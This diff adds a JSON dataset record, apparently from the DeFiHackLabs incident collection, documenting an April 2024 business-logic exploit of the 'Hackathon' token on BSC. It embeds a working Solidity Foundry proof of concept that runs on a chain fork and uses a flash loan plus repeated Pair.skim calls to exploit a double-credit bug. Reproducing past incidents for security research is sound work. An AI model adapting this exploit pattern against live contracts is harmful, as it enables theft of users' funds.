@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240414_hackathon",
+  "slug": "hackathon_businesslogicfl",
+  "vuln_type": "business logic flaw",
+  "protocol_name": "Hackathon",
+  "attack_date": "2024-04-14",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Hackathon - business logic flaw - Lost: ~20K - Lost: ~20K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// TX : https://app.blocksec.com/explorer/tx/bsc/0xea181f730886ece947e255ab508f5af1d0f569fee3368b651d5dbb28549087b5\n// Vulnearable Contract: 0x11cee747Faaf0C0801075253ac28aB503C888888\n// GUY : https://x.com/EXVULSEC/status/1779519508375613827\n// Profit : ~20K USD\n// Root Cause: when `sender == recipient == pair`, the recipient’s balance is credited twice, once in each branch\n\ncontract Exploit is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    IPancakePair Pair = IPancakePair(0xd46f4a4B57D8EC355fe83F9AE75d4cC04DE371ED);\n    IPancakeRouter Router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    IDPPOracle DPP = IDPPOracle(0x6098A5638d8D7e9Ed2f952d35B2b67c34EC6B476);\n    IERC20 BUSD = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 Hackathon = IERC20(0x11cee747Faaf0C0801075253ac28aB503C888888);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 37_854_043);\n        deal(address(BUSD), address(this), 0);\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\n            \"attacker balance BUSD before attack:\", BUSD.balanceOf(address(this)), BUSD.decimals()\n        );\n        DPP.flashLoan(0, 200_000 ether, address(this), new bytes(1));\n        emit log_named_decimal_uint(\n            \"attacker balance BUSD after attack:\", BUSD.balanceOf(address(this)), BUSD.decimals()\n        );\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        BUSD.approve(address(Pair), type(uint256).max);\n        BUSD.approve(address(Router), type(uint256).max);\n        uint256 j = 0;\n        while (j < 10) {\n            uint256 i = 0;\n            swap_token_to_token(address(BUSD), address(Hackathon), 200_000 * 1e18);\n            Hackathon.transfer(address(Pair), Hackathon.balanceOf(address(this)));\n            while (i < 10) {\n                Pair.skim(address(Pair));\n                Pair.skim(address(this));\n                i++;\n            }\n            swap_token_to_token(address(Hackathon), address(BUSD), Hackathon.balanceOf(address(this)));\n            j++;\n        }\n        BUSD.transfer(address(msg.sender), quoteAmount);\n    }\n\n    function swap_token_to_token(address a, address b, uint256 amount) internal {\n        IERC20(a).approve(address(Router), amount);\n        address[] memory path = new address[](2);\n        path[0] = address(a);\n        path[1] = address(b);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(amount, 0, path, address(this), block.timestamp);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-04/Hackathon_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~20K"
+  }
+}
